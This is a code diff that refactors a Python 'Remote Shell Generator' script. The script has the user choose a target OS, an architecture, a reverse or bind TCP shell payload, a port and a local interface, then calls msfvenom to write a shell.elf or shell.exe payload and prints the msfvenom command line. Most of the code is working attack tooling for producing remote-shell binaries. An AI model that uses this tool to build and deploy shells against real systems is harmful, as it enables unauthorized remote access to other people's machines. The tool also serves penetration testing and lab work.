@@ -11,31 +11,6 @@ import subprocess
 
 __version__ = "0.1.0"
 
-parser = argparse.ArgumentParser(
-    description="Run Remote Shell Generator interactively.",
-    allow_abbrev=False,
-)
-parser.add_argument("--version", action="version", version=f"%(prog)s {__version__}")
-parser.parse_args()
-
-if platform.system() != "Linux":
-    sys.exit("This script only runs on Linux.")
-
-import fcntl
-
-try:
-    result = subprocess.run(
-        ["msfvenom", "--version"],
-        capture_output=True,
-        text=True,
-        timeout=5
-    )
-except FileNotFoundError:
-    print("msfvenom is NOT installed")
-    sys.exit(1)
-except subprocess.TimeoutExpired:
-    print("Command timed out")
-    sys.exit(1)
 
 def user_choice(options, prompt):
     """Return a zero-based menu index or the number entered for a numeric prompt."""
@@ -64,6 +39,8 @@ def get_ip(interface):
 
     Uses an ioctl call (`SIOCGIFADDR`) to query the interface address on Linux.
     """
+    import fcntl
+
     # Create a UDP socket for the ioctl query (no data is sent).
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     # Pack the interface name into the struct expected by ioctl.
@@ -80,78 +57,107 @@ def get_ip(interface):
         s.close()
 
 
-# Step 1: Choose target operating system.
-options = ["linux", "windows"]
-choice = user_choice(options, "Enter your choice: ")
-operating_system = options[choice]+"/"
-
-# Step 2: Choose target architecture if linux is used, otherwise Windows CMD is used.
-if operating_system == "linux/":
-    options = ["x64", "x86"]
-    choice = user_choice(options, "Enter your choice: ")
-    architecture = options[choice]+"/"
-else:
-    architecture = ""
-
-# Step 3: Choose payload type.
-options = ["shell_reverse_tcp", "shell_bind_tcp"]
-choice = user_choice(options, "Enter your choice: ")
-payload = options[choice]
-
-# Step 4: Choose the local/remote port used by the payload.
-options = range(1,65535)
-port = user_choice(options, "Enter your desired port: ")
-
-# Step 5: List available network interfaces and let the user pick one with an IPv4 address.
-all_options = os.listdir("/sys/class/net/")
-options = []
-for item in all_options:
-    if get_ip(item):
-        options.append(item)
-
-if not options:
-    print("Error: no interface had an IP address")
-    sys.exit(1)
-
-choice = user_choice(options, "Choose your interface: ")
-ip = get_ip(options[choice])
-
-# Step 6: Chosoe file format output based on operating system chosen
-if operating_system == "linux/":
-    file_format = "elf"
-else:
-    file_format = "exe"
-
-# Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
-
-print("Generating shell...")
-
-# Execute the command to generate the payload file.
-if payload == "shell_reverse_tcp":
-    command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
-    command = [
-        "msfvenom",
-        "-p", f"{operating_system}{architecture}{payload}",
-        "LHOST=" + ip,
-        "LPORT=" + str(port),
-        "-f", file_format
-    ]
-else:
-    command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LPORT={port} -f {file_format} > shell.{file_format}"
-    command = [
-        "msfvenom",
-        "-p", f"{operating_system}{architecture}{payload}",
-        "LPORT=" + str(port),
-        "-f", file_format
-]
-
-with open(f"shell.{file_format}", "wb") as output:
-    subprocess.run(
-        command,
-        stdout=output,
-        stderr=subprocess.PIPE,
-        check=True
+def main():
+    parser = argparse.ArgumentParser(
+        description="Run Remote Shell Generator interactively.",
+        allow_abbrev=False,
     )
+    parser.add_argument("--version", action="version", version=f"%(prog)s {__version__}")
+    parser.parse_args()
 
-# Show the final command so the user can review or reuse it.
-print(command_debug)
+    if platform.system() != "Linux":
+        sys.exit("This script only runs on Linux.")
+
+    try:
+        result = subprocess.run(
+            ["msfvenom", "--version"],
+            capture_output=True,
+            text=True,
+            timeout=5
+        )
+    except FileNotFoundError:
+        print("msfvenom is NOT installed")
+        sys.exit(1)
+    except subprocess.TimeoutExpired:
+        print("Command timed out")
+        sys.exit(1)
+
+    # Step 1: Choose target operating system.
+    options = ["linux", "windows"]
+    choice = user_choice(options, "Enter your choice: ")
+    operating_system = options[choice]+"/"
+
+    # Step 2: Choose target architecture if linux is used, otherwise Windows CMD is used.
+    if operating_system == "linux/":
+        options = ["x64", "x86"]
+        choice = user_choice(options, "Enter your choice: ")
+        architecture = options[choice]+"/"
+    else:
+        architecture = ""
+
+    # Step 3: Choose payload type.
+    options = ["shell_reverse_tcp", "shell_bind_tcp"]
+    choice = user_choice(options, "Enter your choice: ")
+    payload = options[choice]
+
+    # Step 4: Choose the local/remote port used by the payload.
+    options = range(1,65535)
+    port = user_choice(options, "Enter your desired port: ")
+
+    # Step 5: List available network interfaces and let the user pick one with an IPv4 address.
+    all_options = os.listdir("/sys/class/net/")
+    options = []
+    for item in all_options:
+        if get_ip(item):
+            options.append(item)
+
+    if not options:
+        print("Error: no interface had an IP address")
+        sys.exit(1)
+
+    choice = user_choice(options, "Choose your interface: ")
+    ip = get_ip(options[choice])
+
+    # Step 6: Chosoe file format output based on operating system chosen
+    if operating_system == "linux/":
+        file_format = "elf"
+    else:
+        file_format = "exe"
+
+    # Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
+
+    print("Generating shell...")
+
+    # Execute the command to generate the payload file.
+    if payload == "shell_reverse_tcp":
+        command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
+        command = [
+            "msfvenom",
+            "-p", f"{operating_system}{architecture}{payload}",
+            "LHOST=" + ip,
+            "LPORT=" + str(port),
+            "-f", file_format
+        ]
+    else:
+        command_debug = f"msfvenom -p {operating_system}{architecture}{payload} LPORT={port} -f {file_format} > shell.{file_format}"
+        command = [
+            "msfvenom",
+            "-p", f"{operating_system}{architecture}{payload}",
+            "LPORT=" + str(port),
+            "-f", file_format
+    ]
+
+    with open(f"shell.{file_format}", "wb") as output:
+        subprocess.run(
+            command,
+            stdout=output,
+            stderr=subprocess.PIPE,
+            check=True
+        )
+
+    # Show the final command so the user can review or reuse it.
+    print(command_debug)
+
+
+if __name__ == "__main__":
+    main()
